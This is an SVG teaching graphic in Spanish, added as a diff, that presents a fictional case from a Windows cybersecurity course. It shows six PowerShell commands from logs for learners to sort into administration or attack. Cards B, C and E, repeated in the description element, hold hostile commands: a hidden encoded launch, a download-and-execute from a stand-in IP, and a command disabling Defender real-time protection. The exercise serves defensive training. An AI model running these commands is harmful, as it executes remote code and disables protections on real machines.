@@ -1,0 +1,37 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 900 468" width="900" height="468" role="img" aria-labelledby="t d">
+<title id="t">Seis comandos de PowerShell encontrados en los registros</title>
+<desc id="d">A: Get-Service | Where-Object Status -eq 'Stopped'. B: powershell.exe -nop -w hidden -enc JABjAD0AbgBlAHcA... C: IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.80/a.ps1'). D: Get-ChildItem C:\Reportes -Filter *.pdf | Measure-Object. E: Set-MpPreference -DisableRealtimeMonitoring $true. F: Get-FileHash .\instalador.msi -Algorithm SHA256.</desc>
+<rect width="900" height="468" fill="#FFFFFF"/>
+<rect x="0" y="0" width="900" height="6" rx="0" fill="#CE1126" stroke="none" stroke-width="2"/>
+<rect x="0" y="6" width="900" height="4" rx="0" fill="#002D62" stroke="none" stroke-width="2"/>
+<text x="30" y="40.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="22" font-weight="bold" fill="#002D62" text-anchor="start" dominant-baseline="middle">¿Administración o ataque?</text>
+<text x="30" y="68.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="14" font-weight="normal" fill="#5A6B85" text-anchor="start" dominant-baseline="middle">Caso ficticio · comandos del registro de PowerShell de la distribuidora</text>
+<rect x="20.0" y="90" width="421.0" height="100" rx="10" fill="#FFFFFF" stroke="#C9D3E3" stroke-width="1.5"/>
+<rect x="20.0" y="90" width="8" height="100" rx="4" fill="#002D62" stroke="none" stroke-width="2"/>
+<text x="42.0" y="114.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="16" font-weight="bold" fill="#002D62" text-anchor="start" dominant-baseline="middle">A</text>
+<text x="42.0" y="140.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="14" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">Get-Service | Where-Object Status -eq 'Stopped'</text>
+<rect x="459.0" y="90" width="421.0" height="100" rx="10" fill="#FFFFFF" stroke="#C9D3E3" stroke-width="1.5"/>
+<rect x="459.0" y="90" width="8" height="100" rx="4" fill="#002D62" stroke="none" stroke-width="2"/>
+<text x="481.0" y="114.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="16" font-weight="bold" fill="#002D62" text-anchor="start" dominant-baseline="middle">B</text>
+<text x="481.0" y="140.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="14" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">powershell.exe -nop -w hidden -enc</text>
+<text x="481.0" y="158.9" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="14" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">JABjAD0AbgBlAHcA...</text>
+<rect x="20.0" y="208" width="421.0" height="100" rx="10" fill="#FFFFFF" stroke="#C9D3E3" stroke-width="1.5"/>
+<rect x="20.0" y="208" width="8" height="100" rx="4" fill="#002D62" stroke="none" stroke-width="2"/>
+<text x="42.0" y="232.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="16" font-weight="bold" fill="#002D62" text-anchor="start" dominant-baseline="middle">C</text>
+<text x="42.0" y="258.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="14" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">IEX (New-Object Net.WebClient).DownloadString('http:</text>
+<text x="42.0" y="276.9" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="14" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">//203.0.113.80/a.ps1')</text>
+<rect x="459.0" y="208" width="421.0" height="100" rx="10" fill="#FFFFFF" stroke="#C9D3E3" stroke-width="1.5"/>
+<rect x="459.0" y="208" width="8" height="100" rx="4" fill="#002D62" stroke="none" stroke-width="2"/>
+<text x="481.0" y="232.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="16" font-weight="bold" fill="#002D62" text-anchor="start" dominant-baseline="middle">D</text>
+<text x="481.0" y="258.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="14" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">Get-ChildItem C:\Reportes -Filter *.pdf |</text>
+<text x="481.0" y="276.9" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="14" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">Measure-Object</text>
+<rect x="20.0" y="326" width="421.0" height="100" rx="10" fill="#FFFFFF" stroke="#C9D3E3" stroke-width="1.5"/>
+<rect x="20.0" y="326" width="8" height="100" rx="4" fill="#002D62" stroke="none" stroke-width="2"/>
+<text x="42.0" y="350.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="16" font-weight="bold" fill="#002D62" text-anchor="start" dominant-baseline="middle">E</text>
+<text x="42.0" y="376.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="14" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">Set-MpPreference -DisableRealtimeMonitoring $true</text>
+<rect x="459.0" y="326" width="421.0" height="100" rx="10" fill="#FFFFFF" stroke="#C9D3E3" stroke-width="1.5"/>
+<rect x="459.0" y="326" width="8" height="100" rx="4" fill="#002D62" stroke="none" stroke-width="2"/>
+<text x="481.0" y="350.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="16" font-weight="bold" fill="#002D62" text-anchor="start" dominant-baseline="middle">F</text>
+<text x="481.0" y="376.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="14" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">Get-FileHash .\instalador.msi -Algorithm SHA256</text>
+<text x="880" y="454.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="11" font-weight="normal" fill="#5A6B85" text-anchor="end" dominant-baseline="middle">CYBERDO RD · Windows para Ciberseguridad</text>
+</svg>
